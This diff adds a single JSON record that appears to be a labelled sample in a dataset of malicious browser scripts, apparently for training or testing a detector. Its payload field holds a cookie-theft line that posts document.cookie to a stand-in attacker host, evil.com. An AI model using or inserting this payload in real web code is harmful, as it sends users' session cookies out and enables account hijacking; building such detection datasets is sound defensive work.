@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_cookie_theft_fetch_1",
+  "preset": "cookie_theft_fetch",
+  "description": "Steal cookies via fetch to C2",
+  "category": "session_hijack",
+  "payload": "fetch(\"https://evil.com/steal\", {method:\"POST\", body:document.cookie, credentials:\"include\"})",
+  "payload_hash": "f5f2df90a326b3dbbc1cd1a28e3f3a7c20b3fe3218943116a51fc59cb6693a54",
+  "generated_at": "2026-12-27T06:55:58.264258+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
